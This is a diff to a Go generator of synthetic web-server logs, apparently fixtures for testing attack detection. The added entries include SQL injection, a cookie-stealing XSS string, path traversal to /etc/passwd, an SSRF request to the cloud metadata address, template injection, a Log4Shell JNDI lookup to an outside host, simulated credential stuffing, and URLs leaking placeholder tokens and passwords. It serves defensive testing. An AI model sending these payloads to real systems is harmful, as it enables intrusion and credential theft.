@@ -383,7 +383,29 @@ const (
 	fakeBotIP = "3.88.14.201"
 	realBotIP = "66.249.66.1"
 	botUA     = "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"
+	// Someone trying attacks by hand, with a browser's user agent.
+	attackerIP = "198.51.100.66"
+	attackerAt = 11*time.Hour + 5*time.Minute
+	firefoxUA  = "Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0"
+	// Credential stuffing: 40 addresses, one user agent, three tries each.
+	stuffAt      = 13 * time.Hour
+	stuffClients = 40
+	appUA        = "ShopApp/3.2 (iPhone; iOS 17.5)"
+	// A token for the leaky app's URLs: a JWT's look, nothing in it.
+	sampleJWT = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJzYW1wbGUtdXNlciJ9.c2FtcGxlLXNpZ25hdHVyZQ"
 )
+
+// attacks are the attacker's requests: path, status and user agent (""
+// for firefoxUA). Two SQL injections got a 200 and a 500.
+var attacks = []struct{ path, status, agent string }{
+	{"/products?id=42%27%20OR%20%271%27%3D%271", "200", ""},
+	{"/products?id=42+union+all+select+null,version()--", "500", ""},
+	{"/api/search?q=%3Cscript%3Ealert(document.cookie)%3C%2Fscript%3E", "200", ""},
+	{"/download?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd", "400", ""},
+	{"/api/fetch?url=http://169.254.169.254/latest/meta-data/iam/", "403", ""},
+	{"/hello?name={{7*7}}", "200", ""},
+	{"/", "404", "${jndi:ldap://203.0.113.99:1389/a}"},
+}
 
 var probes = []string{"/.env", "/.git/config", "/wp-login.php", "/wp-admin/install.php", "/xmlrpc.php", "/phpmyadmin/",
 	"/.aws/credentials", "/server-status", "/actuator/env", "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
@@ -414,6 +436,46 @@ func writeScanners(dir string, r *rand.Rand, day time.Time, files int) (string, 
 		reqs = append(reqs, req{day.Add(burstAt + time.Duration(i)*300*time.Millisecond),
 			burstIP, "GET", fmt.Sprintf("/api/search?q=item%d", i), "python-requests/2.32.3", "200"})
 	}
+	for i, a := range attacks { // a minute apart
+		agent := a.agent
+		if agent == "" {
+			agent = firefoxUA
+		}
+		reqs = append(reqs, req{day.Add(attackerAt + time.Duration(i)*time.Minute), attackerIP, "GET", a.path, agent, a.status})
+	}
+	for i := 0; i < 60; i++ { // ordinary logins through the day, now and then a typo first
+		ip := fmt.Sprintf("192.0.2.%d", 100+i)
+		at := day.Add(time.Duration(i)*20*time.Minute + time.Duration(r.Intn(600))*time.Second)
+		if i%10 == 3 {
+			reqs = append(reqs, req{at, ip, "POST", "/api/login", agents[0], "401"})
+			at = at.Add(20 * time.Second)
+		}
+		reqs = append(reqs, req{at, ip, "POST", "/api/login", agents[0], "200"})
+	}
+	for c := 0; c < stuffClients; c++ { // one of 120 tries gets in
+		ip := fmt.Sprintf("203.0.113.%d", 100+c)
+		for k := 0; k < 3; k++ {
+			status := "401"
+			if c == 17 && k == 2 {
+				status = "200"
+			}
+			reqs = append(reqs, req{day.Add(stuffAt + time.Duration(c)*time.Minute + time.Duration(k*7+r.Intn(5))*time.Second),
+				ip, "POST", "/api/login", firefoxUA, status})
+		}
+	}
+	// URLs that carry what they shouldn't: an app's token, email
+	// addresses, a key in a report link, a password in a form sent by GET.
+	for i := 0; i < 30; i++ {
+		reqs = append(reqs, req{day.Add(time.Duration(i)*45*time.Minute + time.Duration(r.Intn(900))*time.Second),
+			fmt.Sprintf("198.51.100.%d", 200+i%6), "GET", "/api/orders?access_token=" + sampleJWT, appUA, "200"})
+	}
+	for i, who := range []string{"ann", "bo", "cy", "di"} {
+		reqs = append(reqs, req{day.Add(10*time.Hour + time.Duration(i)*37*time.Minute), fmt.Sprintf("192.0.2.%d", 170+i), "GET",
+			"/password-reset?email=" + who + "%40example.com", agents[2], "200"})
+	}
+	reqs = append(reqs, req{day.Add(6*time.Hour + 30*time.Minute), "10.0.5.20", "GET", "/api/report.csv?api_key=AKIAIOSFODNN7EXAMPLE&month=11", "curl/8.7.1", "200"},
+		req{day.Add(6*time.Hour + 31*time.Minute), "10.0.5.20", "GET", "/api/report.csv?api_key=AKIAIOSFODNN7EXAMPLE&month=12", "curl/8.7.1", "200"},
+		req{day.Add(15*time.Hour + 2*time.Minute), "192.0.2.180", "GET", "/legacy/login?user=ann&password=hunter2", agents[1], "302"})
 	for i := 0; i < 96; i++ { // two crawlers, through the day
 		for _, ip := range []string{realBotIP, fakeBotIP} {
 			reqs = append(reqs, req{day.Add(time.Duration(i)*15*time.Minute + time.Duration(r.Intn(600))*time.Second),
